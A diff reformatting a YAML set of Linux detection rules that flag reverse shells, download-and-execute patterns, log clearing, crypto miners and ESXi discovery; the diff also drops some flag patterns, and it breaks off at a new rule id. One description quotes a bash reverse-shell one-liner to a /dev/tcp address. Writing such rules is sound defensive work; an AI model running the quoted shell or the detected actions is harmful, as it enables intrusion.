@@ -1,1119 +1,2078 @@
 id: SIGMA-DDB26B7644
-name: "Persistence Via Sudoers Files"
-description: "Detects the creation or modification of the main \"/etc/sudoers\" file or files within the \"/etc/sudoers.d/\" directory on Linux systems. Adversaries may alter sudoers configuration to execute commands with elevated privile"
+name: Persistence Via Sudoers Files
+description: Detects the creation or modification of the main "/etc/sudoers" file
+  or files within the "/etc/sudoers.d/" directory on Linux systems. Adversaries may
+  alter sudoers configuration to execute commands with elevated privile
 severity: 8
-mitre: [T1548.003]
+mitre:
+- T1548.003
 match:
-  source: "syslog"
-  message|contains: ["/usr/bin/dpkg"]
+  source: syslog
+  message|contains:
+  - /usr/bin/dpkg
 ---
 id: SIGMA-35A05C6090
-name: "Wget Creating Files in Tmp Directory"
-description: "Detects the use of wget to download content in a temporary directory such as \"/tmp\" or \"/var/tmp\""
+name: Wget Creating Files in Tmp Directory
+description: Detects the use of wget to download content in a temporary directory
+  such as "/tmp" or "/var/tmp"
 severity: 8
-mitre: [T1105]
+mitre:
+- T1105
 match:
-  source: "syslog"
-  message|contains: ["/wget"]
+  source: syslog
+  message|contains:
+  - /wget
 ---
 id: SIGMA-83DCD9F69C
-name: "Linux Reverse Shell Indicator"
-description: "Detects a bash contecting to a remote IP address (often found when actors do something like 'bash -i >& /dev/tcp/10.0.0.1/4242 0>&1')"
+name: Linux Reverse Shell Indicator
+description: Detects a bash contecting to a remote IP address (often found when actors
+  do something like 'bash -i >& /dev/tcp/10.0.0.1/4242 0>&1')
 severity: 14
-mitre: [T1059.004]
+mitre:
+- T1059.004
 match:
-  source: "syslog"
-  message|contains: ["/bin/bash"]
+  source: syslog
+  message|contains:
+  - /bin/bash
 ---
 id: SIGMA-BB382FD5B4
-name: "Shell Invocation via Apt - Linux"
-description: "Detects the use of the \"apt\" and \"apt-get\" commands to execute a shell or proxy commands. Such behavior may be associated with privilege escalation, unauthorized command execution, or to break out from restricted environ"
+name: Shell Invocation via Apt - Linux
+description: Detects the use of the "apt" and "apt-get" commands to execute a shell
+  or proxy commands. Such behavior may be associated with privilege escalation, unauthorized
+  command execution, or to break out from restricted environ
 severity: 8
-mitre: [T1083]
+mitre:
+- T1083
 match:
-  source: "syslog"
-  message|contains: ["/apt", "/apt-get", "apt::update::pre-invoke::="]
+  source: syslog
+  message|contains:
+  - /apt
+  - /apt-get
+  - apt::update::pre-invoke::=
 ---
 id: SIGMA-D2D642D7B3
-name: "Scheduled Task/Job At"
-description: "Detects the use of at/atd which are utilities that are used to schedule tasks. They are often abused by adversaries to maintain persistence or to perform task scheduling for initial or recurring execution of malicious co"
+name: Scheduled Task/Job At
+description: Detects the use of at/atd which are utilities that are used to schedule
+  tasks. They are often abused by adversaries to maintain persistence or to perform
+  task scheduling for initial or recurring execution of malicious co
 severity: 5
-mitre: [T1053.002]
+mitre:
+- T1053.002
 match:
-  source: "syslog"
-  message|contains: ["/at", "/atd"]
+  source: syslog
+  message|contains:
+  - /at
+  - /atd
 ---
 id: SIGMA-BED26DEA45
-name: "Audit Rules Deleted Via Auditctl"
-description: "Detects the execution of 'auditctl' with the '-D' command line parameter, which deletes all configured audit rules and watches on Linux systems. This technique is commonly used by attackers to disable audit logging and c"
+name: Audit Rules Deleted Via Auditctl
+description: Detects the execution of 'auditctl' with the '-D' command line parameter,
+  which deletes all configured audit rules and watches on Linux systems. This technique
+  is commonly used by attackers to disable audit logging and c
 severity: 11
-mitre: [T1685.004]
+mitre:
+- T1685.004
 match:
-  source: "syslog"
-  message|contains: ["/auditctl", "-d"]
+  source: syslog
+  message|contains:
+  - /auditctl
 ---
 id: SIGMA-36388120B3
-name: "Kaspersky Endpoint Security Stopped Via CommandLine - Linux"
-description: "Detects execution of the Kaspersky init.d stop script on Linux systems either directly or via systemctl. This activity may indicate a manual interruption of the antivirus service by an administrator, or it could be a sig"
+name: Kaspersky Endpoint Security Stopped Via CommandLine - Linux
+description: Detects execution of the Kaspersky init.d stop script on Linux systems
+  either directly or via systemctl. This activity may indicate a manual interruption
+  of the antivirus service by an administrator, or it could be a sig
 severity: 11
-mitre: [T1685]
+mitre:
+- T1685
 match:
-  source: "syslog"
-  message|contains: ["/systemctl", "/bash", "/sh", "stop", "kesl"]
+  source: syslog
+  message|contains:
+  - /systemctl
+  - /bash
+  - /sh
+  - stop
+  - kesl
 ---
 id: SIGMA-8C1A5675CB
-name: "Suspicious Invocation of Shell via AWK - Linux"
-description: "Detects the execution of \"awk\" or it's sibling commands, to invoke a shell using the system() function. This behavior is commonly associated with attempts to execute arbitrary commands or escalate privileges, potentially"
+name: Suspicious Invocation of Shell via AWK - Linux
+description: Detects the execution of "awk" or it's sibling commands, to invoke a
+  shell using the system() function. This behavior is commonly associated with attempts
+  to execute arbitrary commands or escalate privileges, potentially
 severity: 11
-mitre: [T1059]
+mitre:
+- T1059
 match:
-  source: "syslog"
-  message|contains: ["/awk", "/gawk", "/mawk", "/nawk", "begin {system", "/bin/bash", "/bin/dash", "/bin/fish", "/bin/sh", "/bin/zsh"]
+  source: syslog
+  message|contains:
+  - /awk
+  - /gawk
+  - /mawk
+  - /nawk
+  - begin {system
+  - /bin/bash
+  - /bin/dash
+  - /bin/fish
+  - /bin/sh
+  - /bin/zsh
 ---
 id: SIGMA-E2072CAB8C
-name: "Decode Base64 Encoded Text"
-description: "Detects usage of base64 utility to decode arbitrary base64-encoded text"
+name: Decode Base64 Encoded Text
+description: Detects usage of base64 utility to decode arbitrary base64-encoded text
 severity: 5
-mitre: [T1027]
+mitre:
+- T1027
 match:
-  source: "syslog"
-  message|contains: ["/base64", "-d"]
+  source: syslog
+  message|contains:
+  - /base64
 ---
 id: SIGMA-BA592C6D68
-name: "Linux Base64 Encoded Pipe to Shell"
-description: "Detects suspicious process command line that uses base64 encoded input for execution with a shell"
+name: Linux Base64 Encoded Pipe to Shell
+description: Detects suspicious process command line that uses base64 encoded input
+  for execution with a shell
 severity: 8
-mitre: [T1140]
+mitre:
+- T1140
 match:
-  source: "syslog"
-  message|contains: ["base64"]
+  source: syslog
+  message|contains:
+  - base64
 ---
 id: SIGMA-FE2F966341
-name: "Linux Base64 Encoded Shebang In CLI"
-description: "Detects the presence of a base64 version of the shebang in the commandline, which could indicate a malicious payload about to be decoded"
+name: Linux Base64 Encoded Shebang In CLI
+description: Detects the presence of a base64 version of the shebang in the commandline,
+  which could indicate a malicious payload about to be decoded
 severity: 8
-mitre: [T1140]
+mitre:
+- T1140
 match:
-  source: "syslog"
-  message|contains: ["iyevymlul2jhc2", "iyevymlul2rhc2", "iyevymlul3pza", "iyevymlul2zpc2", "iyevymlul3no"]
+  source: syslog
+  message|contains:
+  - iyevymlul2jhc2
+  - iyevymlul2rhc2
+  - iyevymlul3pza
+  - iyevymlul2zpc2
+  - iyevymlul3no
 ---
 id: SIGMA-6104E693A7
-name: "Bash Interactive Shell"
-description: "Detects execution of the bash shell with the interactive flag \"-i\"."
+name: Bash Interactive Shell
+description: Detects execution of the bash shell with the interactive flag "-i".
 severity: 5
 match:
-  source: "syslog"
-  message|contains: ["/bash", "-i"]
+  source: syslog
+  message|contains:
+  - /bash
 ---
 id: SIGMA-7692F583BD
-name: "Enable BPF Kprobes Tracing"
-description: "Detects common command used to enable bpf kprobes tracing"
+name: Enable BPF Kprobes Tracing
+description: Detects common command used to enable bpf kprobes tracing
 severity: 8
 match:
-  source: "syslog"
-  message|contains: ["echo 1 >", "/sys/kernel/debug/tracing/events/kprobes/", "/myprobe/enable", "/myretprobe/enable"]
+  source: syslog
+  message|contains:
+  - echo 1 >
+  - /sys/kernel/debug/tracing/events/kprobes/
+  - /myprobe/enable
+  - /myretprobe/enable
 ---
 id: SIGMA-F8341CB2EE
-name: "BPFtrace Unsafe Option Usage"
-description: "Detects the usage of the unsafe bpftrace option"
+name: BPFtrace Unsafe Option Usage
+description: Detects the usage of the unsafe bpftrace option
 severity: 8
-mitre: [T1059.004]
+mitre:
+- T1059.004
 match:
-  source: "syslog"
-  message|contains: ["bpftrace", "--unsafe"]
+  source: syslog
+  message|contains:
+  - bpftrace
+  - --unsafe
 ---
 id: SIGMA-3A716279C1
-name: "Linux Setgid Capability Set on a Binary via Setcap Utility"
-description: "Detects the use of the 'setcap' utility to set the 'setgid' capability (cap_setgid) on a binary file. This capability allows a non privileged process to make arbitrary manipulations of group IDs (GIDs), including setting"
+name: Linux Setgid Capability Set on a Binary via Setcap Utility
+description: Detects the use of the 'setcap' utility to set the 'setgid' capability
+  (cap_setgid) on a binary file. This capability allows a non privileged process to
+  make arbitrary manipulations of group IDs (GIDs), including setting
 severity: 5
-mitre: [T1548, T1554]
+mitre:
+- T1548
+- T1554
 match:
-  source: "syslog"
-  message|contains: ["/setcap", "cap_setgid"]
+  source: syslog
+  message|contains:
+  - /setcap
+  - cap_setgid
 ---
 id: SIGMA-ED447910BC
-name: "Linux Setuid Capability Set on a Binary via Setcap Utility"
-description: "Detects the use of the 'setcap' utility to set the 'setuid' capability (cap_setuid) on a binary file. This capability allows a non privileged process to make arbitrary manipulations of user IDs (UIDs), including setting"
+name: Linux Setuid Capability Set on a Binary via Setcap Utility
+description: Detects the use of the 'setcap' utility to set the 'setuid' capability
+  (cap_setuid) on a binary file. This capability allows a non privileged process to
+  make arbitrary manipulations of user IDs (UIDs), including setting
 severity: 5
-mitre: [T1548, T1554]
+mitre:
+- T1548
+- T1554
 match:
-  source: "syslog"
-  message|contains: ["/setcap", "cap_setuid"]
+  source: syslog
+  message|contains:
+  - /setcap
+  - cap_setuid
 ---
 id: SIGMA-D8D97D5112
-name: "Capabilities Discovery - Linux"
-description: "Detects usage of \"getcap\" binary. This is often used during recon activity to determine potential binaries that can be abused as GTFOBins or other."
+name: Capabilities Discovery - Linux
+description: Detects usage of "getcap" binary. This is often used during recon activity
+  to determine potential binaries that can be abused as GTFOBins or other.
 severity: 5
-mitre: [T1083]
+mitre:
+- T1083
 match:
-  source: "syslog"
-  message|contains: ["/getcap", "-r"]
+  source: syslog
+  message|contains:
+  - /getcap
 ---
 id: SIGMA-DB1AC3BEF6
-name: "Capsh Shell Invocation - Linux"
-description: "Detects the use of the \"capsh\" utility to invoke a shell."
+name: Capsh Shell Invocation - Linux
+description: Detects the use of the "capsh" utility to invoke a shell.
 severity: 11
-mitre: [T1059]
+mitre:
+- T1059
 match:
-  source: "syslog"
-  message|contains: ["/capsh", "--"]
+  source: syslog
+  message|contains:
+  - /capsh
 ---
 id: SIGMA-904F64423B
-name: "Shell Spawned by Celery Worker Process"
-description: "Detects a system shell interpreter being spawned directly by a Celery worker process. This behavior indicates a Python background task execution framework is evaluating raw string input through a shell execution context,"
+name: Shell Spawned by Celery Worker Process
+description: Detects a system shell interpreter being spawned directly by a Celery
+  worker process. This behavior indicates a Python background task execution framework
+  is evaluating raw string input through a shell execution context,
 severity: 8
-mitre: [T1059.004]
+mitre:
+- T1059.004
 match:
-  source: "syslog"
-  message|contains: ["/ash", "/bash", "/busybox", "/csh", "/dash", "/fish", "/ksh", "/sh", "/tcsh", "/zsh", "celery"]
+  source: syslog
+  message|contains:
+  - /ash
+  - /bash
+  - /busybox
+  - /csh
+  - /dash
+  - /fish
+  - /ksh
+  - /sh
+  - /tcsh
+  - /zsh
+  - celery
 ---
 id: SIGMA-34979410E4
-name: "Remove Immutable File Attribute"
-description: "Detects usage of the 'chattr' utility to remove immutable file attribute."
+name: Remove Immutable File Attribute
+description: Detects usage of the 'chattr' utility to remove immutable file attribute.
 severity: 8
-mitre: [T1222.002]
+mitre:
+- T1222.002
 match:
-  source: "syslog"
-  message|contains: ["/chattr", "-i"]
+  source: syslog
+  message|contains:
+  - /chattr
 ---
 id: SIGMA-6419AFD137
-name: "Chmod Targeting Sensitive Directories"
-description: "Detects chmod targeting files in sensitive directory paths on Linux systems. Attackers may use chmod to change permissions of files in these directories to maintain persistence, escalate privileges, or disrupt system ope"
+name: Chmod Targeting Sensitive Directories
+description: Detects chmod targeting files in sensitive directory paths on Linux systems.
+  Attackers may use chmod to change permissions of files in these directories to maintain
+  persistence, escalate privileges, or disrupt system ope
 severity: 8
-mitre: [T1222.002]
+mitre:
+- T1222.002
 match:
-  source: "syslog"
-  message|contains: ["/chmod", "/tmp/", "/.library/", "/etc/", "/opt/", "chmod --reference=/etc/shells", "/update-shells", "/var/lib/dpkg/info/", ".postinst configure", "chmod 700 /tmp/apt-key-gpghome.", "chmod 755 /var/tmp/mkinitramfs", "chmod 0775 /etc/landscape/"]
+  source: syslog
+  message|contains:
+  - /chmod
+  - /tmp/
+  - /.library/
+  - /etc/
+  - /opt/
+  - chmod --reference=/etc/shells
+  - /update-shells
+  - /var/lib/dpkg/info/
+  - .postinst configure
+  - chmod 700 /tmp/apt-key-gpghome.
+  - chmod 755 /var/tmp/mkinitramfs
+  - chmod 0775 /etc/landscape/
 ---
 id: SIGMA-F2BED78299
-name: "Linux Sudo Chroot Execution"
-description: "Detects the execution of 'sudo' command with '--chroot' option, which is used to change the root directory for command execution. Attackers may use this technique to evade detection and execute commands in a modified env"
+name: Linux Sudo Chroot Execution
+description: Detects the execution of 'sudo' command with '--chroot' option, which
+  is used to change the root directory for command execution. Attackers may use this
+  technique to evade detection and execute commands in a modified env
 severity: 5
-mitre: [T1068]
+mitre:
+- T1068
 match:
-  source: "syslog"
-  message|contains: ["/sudo", "--chroot", "sudo -r"]
+  source: syslog
+  message|contains:
+  - /sudo
+  - --chroot
+  - sudo -r
 ---
 id: SIGMA-80915F599B
-name: "Linux Logs Clearing Attempts"
-description: "Detects logs clearing attempts on Linux systems via utilities such as 'rm', 'rmdir', 'shred', and 'unlink' targeting log files and directories. Adversaries often try to clear logs to cover their tracks after performing m"
+name: Linux Logs Clearing Attempts
+description: Detects logs clearing attempts on Linux systems via utilities such as
+  'rm', 'rmdir', 'shred', and 'unlink' targeting log files and directories. Adversaries
+  often try to clear logs to cover their tracks after performing m
 severity: 8
-mitre: [T1685.006]
+mitre:
+- T1685.006
 match:
-  source: "syslog"
-  message|contains: ["/rm", "/rmdir", "/shred", "/unlink", "/var/log", "/var/spool/mail", "rm -f /var/log/sysstat/", "rm -f -- /var/log//dmesg"]
+  source: syslog
+  message|contains:
+  - /rm
+  - /rmdir
+  - /shred
+  - /unlink
+  - /var/log
+  - /var/spool/mail
+  - rm -f /var/log/sysstat/
+  - rm -f -- /var/log//dmesg
 ---
 id: SIGMA-3FCC9B3539
-name: "Syslog Clearing or Removal Via System Utilities"
-description: "Detects specific commands commonly used to remove or empty the syslog. Which is a technique often used by attacker as a method to hide their tracks"
+name: Syslog Clearing or Removal Via System Utilities
+description: Detects specific commands commonly used to remove or empty the syslog.
+  Which is a technique often used by attacker as a method to hide their tracks
 severity: 11
-mitre: [T1685.006]
+mitre:
+- T1685.006
 match:
-  source: "syslog"
-  message|contains: ["/var/log/syslog", "/rm", "-r", "-f", "-rf", "/unlink", "/mv", "/truncate", "0", "-s", "-c", "--size"]
+  source: syslog
+  message|contains:
+  - /var/log/syslog
+  - /rm
+  - -rf
+  - /unlink
+  - /mv
+  - /truncate
+  - --size
 ---
 id: SIGMA-EC127035A6
-name: "Clipboard Collection with Xclip Tool"
-description: "Detects attempts to collect data stored in the clipboard from users with the usage of xclip tool. Xclip has to be installed. Highly recommended using rule on servers, due to high usage of clipboard utilities on user work"
+name: Clipboard Collection with Xclip Tool
+description: Detects attempts to collect data stored in the clipboard from users with
+  the usage of xclip tool. Xclip has to be installed. Highly recommended using rule
+  on servers, due to high usage of clipboard utilities on user work
 severity: 5
-mitre: [T1115]
+mitre:
+- T1115
 match:
-  source: "syslog"
-  message|contains: ["xclip", "-sel", "clip", "-o"]
+  source: syslog
+  message|contains:
+  - xclip
+  - -sel
+  - clip
 ---
 id: SIGMA-FA4AAED54F
-name: "Copy Passwd Or Shadow From TMP Path"
-description: "Detects when the file \"passwd\" or \"shadow\" is copied from tmp path"
+name: Copy Passwd Or Shadow From TMP Path
+description: Detects when the file "passwd" or "shadow" is copied from tmp path
 severity: 11
-mitre: [T1552.001]
+mitre:
+- T1552.001
 match:
-  source: "syslog"
-  message|contains: ["/cp", "/tmp/", "passwd", "shadow"]
+  source: syslog
+  message|contains:
+  - /cp
+  - /tmp/
+  - passwd
+  - shadow
 ---
 id: SIGMA-403ED92CB7
-name: "Crontab Enumeration"
-description: "Detects usage of crontab to list the tasks of the user"
+name: Crontab Enumeration
+description: Detects usage of crontab to list the tasks of the user
 severity: 5
-mitre: [T1007]
+mitre:
+- T1007
 match:
-  source: "syslog"
-  message|contains: ["/crontab", "-l"]
+  source: syslog
+  message|contains:
+  - /crontab
 ---
 id: SIGMA-C2E234DE03
-name: "Remove Scheduled Cron Task/Job"
-description: "Detects usage of the 'crontab' utility to remove the current crontab. This is a common occurrence where cryptocurrency miners compete against each other by removing traces of other miners to hijack the maximum amount of"
+name: Remove Scheduled Cron Task/Job
+description: Detects usage of the 'crontab' utility to remove the current crontab.
+  This is a common occurrence where cryptocurrency miners compete against each other
+  by removing traces of other miners to hijack the maximum amount of
 severity: 8
 match:
-  source: "syslog"
-  message|contains: ["crontab", "-r"]
+  source: syslog
+  message|contains:
+  - crontab
 ---
 id: SIGMA-9069EA3CB2
-name: "Linux Crypto Mining Indicators"
-description: "Detects command line parameters or strings often used by crypto miners"
+name: Linux Crypto Mining Indicators
+description: Detects command line parameters or strings often used by crypto miners
 severity: 11
-mitre: [T1496]
+mitre:
+- T1496
 match:
-  source: "syslog"
-  message|contains: ["--cpu-priority=", "--donate-level=0", "-o pool.", "--nicehash", "--algo=rx/0", "stratum+tcp://", "stratum+udp://", "sh -c /sbin/modprobe msr allow_writes=on", "ls1kb25hdgutbgv2zww9", "0tzg9uyxrllwxldmvsp", "tlwrvbmf0zs1szxzlbd", "c3ryyxr1bst0y3a6ly"]
+  source: syslog
+  message|contains:
+  - --cpu-priority=
+  - --donate-level=0
+  - -o pool.
+  - --nicehash
+  - --algo=rx/0
+  - stratum+tcp://
+  - stratum+udp://
+  - sh -c /sbin/modprobe msr allow_writes=on
+  - ls1kb25hdgutbgv2zww9
+  - 0tzg9uyxrllwxldmvsp
+  - tlwrvbmf0zs1szxzlbd
+  - c3ryyxr1bst0y3a6ly
 ---
 id: SIGMA-EA34FB97E2
-name: "Curl Usage on Linux"
-description: "Detects a curl process start on linux, which indicates a file download from a remote location or a simple web request to a remote server"
+name: Curl Usage on Linux
+description: Detects a curl process start on linux, which indicates a file download
+  from a remote location or a simple web request to a remote server
 severity: 5
-mitre: [T1105]
+mitre:
+- T1105
 match:
-  source: "syslog"
-  message|contains: ["/curl"]
+  source: syslog
+  message|contains:
+  - /curl
 ---
 id: SIGMA-A2D9E2F30F
-name: "Suspicious Download and Execute Pattern via Curl/Wget"
-description: "Detects suspicious use of command-line tools such as curl or wget to download remote content - particularly scripts - into temporary directories (e.g., /dev/shm, /tmp), followed by immediate execution, indicating potenti"
+name: Suspicious Download and Execute Pattern via Curl/Wget
+description: Detects suspicious use of command-line tools such as curl or wget to
+  download remote content - particularly scripts - into temporary directories (e.g.,
+  /dev/shm, /tmp), followed by immediate execution, indicating potenti
 severity: 11
-mitre: [T1059.004, T1203]
+mitre:
+- T1059.004
+- T1203
 match:
-  source: "syslog"
-  message|contains: ["/curl", "/wget", "/tmp/", "/dev/shm/", "sh -c"]
+  source: syslog
+  message|contains:
+  - /curl
+  - /wget
+  - /tmp/
+  - /dev/shm/
+  - sh -c
 ---
 id: SIGMA-2953194BE3
-name: "DD File Overwrite"
-description: "Detects potential overwriting and deletion of a file using DD."
+name: DD File Overwrite
+description: Detects potential overwriting and deletion of a file using DD.
 severity: 5
-mitre: [T1485]
+mitre:
+- T1485
 match:
-  source: "syslog"
-  message|contains: ["/bin/dd", "/usr/bin/dd", "of=", "if=/dev/zero", "if=/dev/null"]
+  source: syslog
+  message|contains:
+  - /bin/dd
+  - /usr/bin/dd
+  - of=
+  - if=/dev/zero
+  - if=/dev/null
 ---
 id: SIGMA-4CAD6C64D6
-name: "Potential Linux Process Code Injection Via DD Utility"
-description: "Detects the injection of code by overwriting the memory map of a Linux process using the \"dd\" Linux command."
+name: Potential Linux Process Code Injection Via DD Utility
+description: Detects the injection of code by overwriting the memory map of a Linux
+  process using the "dd" Linux command.
 severity: 8
-mitre: [T1055.009]
+mitre:
+- T1055.009
 match:
-  source: "syslog"
-  message|contains: ["/dd", "of=", "/proc/", "/mem"]
+  source: syslog
+  message|contains:
+  - /dd
+  - of=
+  - /proc/
+  - /mem
 ---
 id: SIGMA-84C9E83C59
-name: "UFW Disable Attempt"
-description: "Detects attempts to disable the Uncomplicated Firewall (UFW) on Linux systems. UFW is a popular firewall management tool that provides an easy-to-use interface for configuring firewall rules. Disabling UFW can leave a sy"
+name: UFW Disable Attempt
+description: Detects attempts to disable the Uncomplicated Firewall (UFW) on Linux
+  systems. UFW is a popular firewall management tool that provides an easy-to-use
+  interface for configuring firewall rules. Disabling UFW can leave a sy
 severity: 8
-mitre: [T1686]
+mitre:
+- T1686
 match:
-  source: "syslog"
-  message|contains: ["/ufw-init", "force-stop", "stop", "flush", "ufw", "disable"]
+  source: syslog
+  message|contains:
+  - /ufw-init
+  - force-stop
+  - stop
+  - flush
+  - ufw
+  - disable
 ---
 id: SIGMA-067D823871
-name: "Linux Doas Tool Execution"
-description: "Detects the doas tool execution in linux host platform. This utility tool allow standard users to perform tasks as root, the same way sudo does."
+name: Linux Doas Tool Execution
+description: Detects the doas tool execution in linux host platform. This utility
+  tool allow standard users to perform tasks as root, the same way sudo does.
 severity: 5
-mitre: [T1548]
+mitre:
+- T1548
 match:
-  source: "syslog"
-  message|contains: ["/doas"]
+  source: syslog
+  message|contains:
+  - /doas
 ---
 id: SIGMA-BED978F87F
-name: "Shell Invocation via Env Command - Linux"
-description: "Detects the use of the env command to invoke a shell. This may indicate an attempt to bypass restricted environments, escalate privileges, or execute arbitrary commands."
+name: Shell Invocation via Env Command - Linux
+description: Detects the use of the env command to invoke a shell. This may indicate
+  an attempt to bypass restricted environments, escalate privileges, or execute arbitrary
+  commands.
 severity: 11
-mitre: [T1059.004]
+mitre:
+- T1059.004
 match:
-  source: "syslog"
-  message|contains: ["/env", "/bin/bash", "/bin/dash", "/bin/fish", "/bin/sh", "/bin/zsh"]
+  source: syslog
+  message|contains:
+  - /env
+  - /bin/bash
+  - /bin/dash
+  - /bin/fish
+  - /bin/sh
+  - /bin/zsh
 ---
 id: SIGMA-33E814E01F
-name: "ESXi Network Configuration Discovery Via ESXCLI"
-description: "Detects execution of the \"esxcli\" command with the \"network\" flag in order to retrieve information about the network configuration."
+name: ESXi Network Configuration Discovery Via ESXCLI
+description: Detects execution of the "esxcli" command with the "network" flag in
+  order to retrieve information about the network configuration.
 severity: 8
-mitre: [T1033, T1007, T1059.012]
+mitre:
+- T1033
+- T1007
+- T1059.012
 match:
-  source: "syslog"
-  message|contains: ["/esxcli", "network", "get", "list"]
+  source: syslog
+  message|contains:
+  - /esxcli
+  - network
+  - get
+  - list
 ---
 id: SIGMA-9691F58D92
-name: "ESXi Admin Permission Assigned To Account Via ESXCLI"
-description: "Detects execution of the \"esxcli\" command with the \"system\" and \"permission\" flags in order to assign admin permissions to an account."
+name: ESXi Admin Permission Assigned To Account Via ESXCLI
+description: Detects execution of the "esxcli" command with the "system" and "permission"
+  flags in order to assign admin permissions to an account.
 severity: 11
-mitre: [T1059.012, T1098]
+mitre:
+- T1059.012
+- T1098
 match:
-  source: "syslog"
-  message|contains: ["/esxcli", "system", "permission", "set", "admin"]
+  source: syslog
+  message|contains:
+  - /esxcli
+  - system
+  - permission
+  - set
+  - admin
 ---
 id: SIGMA-F41DADA53F
-name: "ESXi Storage Information Discovery Via ESXCLI"
-description: "Detects execution of the \"esxcli\" command with the \"storage\" flag in order to retrieve information about the storage status and other related information. Seen used by malware such as DarkSide and LockBit."
+name: ESXi Storage Information Discovery Via ESXCLI
+description: Detects execution of the "esxcli" command with the "storage" flag in
+  order to retrieve information about the storage status and other related information.
+  Seen used by malware such as DarkSide and LockBit.
 severity: 8
-mitre: [T1033, T1007, T1059.012]
+mitre:
+- T1033
+- T1007
+- T1059.012
 match:
-  source: "syslog"
-  message|contains: ["/esxcli", "storage", "get", "list"]
+  source: syslog
+  message|contains:
+  - /esxcli
+  - storage
+  - get
+  - list
 ---
 id: SIGMA-38EB1DBB01
-name: "ESXi Syslog Configuration Change Via ESXCLI"
-description: "Detects changes to the ESXi syslog configuration via \"esxcli\""
+name: ESXi Syslog Configuration Change Via ESXCLI
+description: Detects changes to the ESXi syslog configuration via "esxcli"
 severity: 8
-mitre: [T1685, T1690, T1059.012]
+mitre:
+- T1685
+- T1690
+- T1059.012
 match:
-  source: "syslog"
-  message|contains: ["/esxcli", "system", "syslog", "config", "set"]
+  source: syslog
+  message|contains:
+  - /esxcli
+  - system
+  - syslog
+  - config
+  - set
 ---
 id: SIGMA-E80273E19F
-name: "ESXi System Information Discovery Via ESXCLI"
-description: "Detects execution of the \"esxcli\" command with the \"system\" flag in order to retrieve information about the different component of the system. Such as accounts, modules, NTP, etc."
+name: ESXi System Information Discovery Via ESXCLI
+description: Detects execution of the "esxcli" command with the "system" flag in order
+  to retrieve information about the different component of the system. Such as accounts,
+  modules, NTP, etc.
 severity: 8
-mitre: [T1033, T1007, T1059.012]
+mitre:
+- T1033
+- T1007
+- T1059.012
 match:
-  source: "syslog"
-  message|contains: ["/esxcli", "system", "get", "list"]
+  source: syslog
+  message|contains:
+  - /esxcli
+  - system
+  - get
+  - list
 ---
 id: SIGMA-B28E4EB38B
-name: "ESXi Account Creation Via ESXCLI"
-description: "Detects user account creation on ESXi system via esxcli"
+name: ESXi Account Creation Via ESXCLI
+description: Detects user account creation on ESXi system via esxcli
 severity: 8
-mitre: [T1136, T1059.012]
+mitre:
+- T1136
+- T1059.012
 match:
-  source: "syslog"
-  message|contains: ["/esxcli", "system", "account", "add"]
+  source: syslog
+  message|contains:
+  - /esxcli
+  - system
+  - account
+  - add
 ---
 id: SIGMA-5F1573A736
-name: "ESXi VM List Discovery Via ESXCLI"
-description: "Detects execution of the \"esxcli\" command with the \"vm\" flag in order to retrieve information about the installed VMs."
+name: ESXi VM List Discovery Via ESXCLI
+description: Detects execution of the "esxcli" command with the "vm" flag in order
+  to retrieve information about the installed VMs.
 severity: 8
-mitre: [T1033, T1007, T1059.012]
+mitre:
+- T1033
+- T1007
+- T1059.012
 match:
-  source: "syslog"
-  message|contains: ["/esxcli", "vm process", "list"]
+  source: syslog
+  message|contains:
+  - /esxcli
+  - vm process
+  - list
 ---
 id: SIGMA-2992AC4D31
-name: "ESXi VM Kill Via ESXCLI"
-description: "Detects execution of the \"esxcli\" command with the \"vm\" and \"kill\" flag in order to kill/shutdown a specific VM."
+name: ESXi VM Kill Via ESXCLI
+description: Detects execution of the "esxcli" command with the "vm" and "kill" flag
+  in order to kill/shutdown a specific VM.
 severity: 8
-mitre: [T1059.012, T1529]
+mitre:
+- T1059.012
+- T1529
 match:
-  source: "syslog"
-  message|contains: ["/esxcli", "vm process", "kill"]
+  source: syslog
+  message|contains:
+  - /esxcli
+  - vm process
+  - kill
 ---
 id: SIGMA-D54C2F06AC
-name: "ESXi VSAN Information Discovery Via ESXCLI"
-description: "Detects execution of the \"esxcli\" command with the \"vsan\" flag in order to retrieve information about virtual storage. Seen used by malware such as DarkSide."
+name: ESXi VSAN Information Discovery Via ESXCLI
+description: Detects execution of the "esxcli" command with the "vsan" flag in order
+  to retrieve information about virtual storage. Seen used by malware such as DarkSide.
 severity: 8
-mitre: [T1033, T1007, T1059.012]
+mitre:
+- T1033
+- T1007
+- T1059.012
 match:
-  source: "syslog"
-  message|contains: ["/esxcli", "vsan", "get", "list"]
+  source: syslog
+  message|contains:
+  - /esxcli
+  - vsan
+  - get
+  - list
 ---
 id: SIGMA-D3FEB4EEFF
-name: "File and Directory Discovery - Linux"
-description: "Detects usage of system utilities such as \"find\", \"tree\", \"findmnt\", etc, to discover files, directories and network shares."
+name: File and Directory Discovery - Linux
+description: Detects usage of system utilities such as "find", "tree", "findmnt",
+  etc, to discover files, directories and network shares.
 severity: 4
-mitre: [T1083]
+mitre:
+- T1083
 match:
-  source: "syslog"
-  message|contains: ["/file", "(.){200,}", "/ls", "-r", "/find", "/tree", "/findmnt", "/mlocate"]
+  source: syslog
+  message|contains:
+  - /file
+  - (.){200,}
+  - /ls
+  - /find
+  - /tree
+  - /findmnt
+  - /mlocate
 ---
 id: SIGMA-30AED7B6D2
-name: "File Deletion"
-description: "Detects file deletion using \"rm\", \"shred\" or \"unlink\" commands which are used often by adversaries to delete files left behind by the actions of their intrusion activity"
+name: File Deletion
+description: Detects file deletion using "rm", "shred" or "unlink" commands which
+  are used often by adversaries to delete files left behind by the actions of their
+  intrusion activity
 severity: 4
-mitre: [T1070.004]
+mitre:
+- T1070.004
 match:
-  source: "syslog"
-  message|contains: ["/rm", "/shred", "/unlink"]
+  source: syslog
+  message|contains:
+  - /rm
+  - /shred
+  - /unlink
 ---
 id: SIGMA-6ADFBF8F52
-name: "Shell Execution via Find - Linux"
-description: "Detects the use of the find command to execute a shell. Such behavior may be associated with privilege escalation, unauthorized command execution, or exploitation attempt."
+name: Shell Execution via Find - Linux
+description: Detects the use of the find command to execute a shell. Such behavior
+  may be associated with privilege escalation, unauthorized command execution, or
+  exploitation attempt.
 severity: 11
-mitre: [T1083]
+mitre:
+- T1083
 match:
-  source: "syslog"
-  message|contains: ["/find", ".", "-exec", "/bin/bash", "/bin/dash", "/bin/fish", "/bin/sh", "/bin/zsh"]
+  source: syslog
+  message|contains:
+  - /find
+  - -exec
+  - /bin/bash
+  - /bin/dash
+  - /bin/fish
+  - /bin/sh
+  - /bin/zsh
 ---
 id: SIGMA-4B09C71E42
